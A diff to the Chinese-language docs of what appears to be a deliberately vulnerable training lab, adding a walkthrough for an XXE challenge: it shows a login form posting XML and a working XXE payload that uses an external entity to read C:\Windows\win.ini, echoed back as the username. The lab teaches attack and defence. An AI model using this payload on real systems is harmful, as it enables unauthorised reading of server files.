@@ -9,6 +9,35 @@ XXE漏洞是指XML外部实体注入漏洞（XML External Entity Injection），
 3. 采用安全编码实践，例如使用SAX解析器，对解析器进行安全配置等。
 4. 对Web应用程序进行安全漏洞扫描和渗透测试，及时发现和修复漏洞。
 
+# 攻略
+
+## 1) 提交XML解析
+
+> 考察：了解XML攻击方式
+
+任意输入用户名和密码进行提交。
+
+![image-20240726155056725](https://github.com/en0th/ElectricRat/tree/master/pic/image-20240726155056725.png)
+
+发现接口提交了XML数据，观察返回数据，发现返回了用户名信息。
+
+![image-20240726155142764](https://github.com/en0th/ElectricRat/tree/master/pic/image-20240726155142764.png)
+
+参考payload：
+
+```xml
+<!--?xml version="1.0" ?-->
+<!DOCTYPE replace [<!ENTITY ent SYSTEM "file:///C:\Windows\win.ini"> ]>
+<userInfo>
+ <username>&ent;</username>
+ <password>123456</password>
+</userInfo>
+```
+
+通过文件包含的方式读取到了系统文件信息。
+
+![image-20240726155310175](https://github.com/en0th/ElectricRat/tree/master/pic/image-20240726155310175.png)
+
 # 开发思路
 
 解析XML有很多方法，比较常见的有XMLReader、SAXBuilder、SAXReader、SAXParserFactory、Digester、DocumentBuilderFactory等。这些方法默认的解析都存在XXE漏洞。
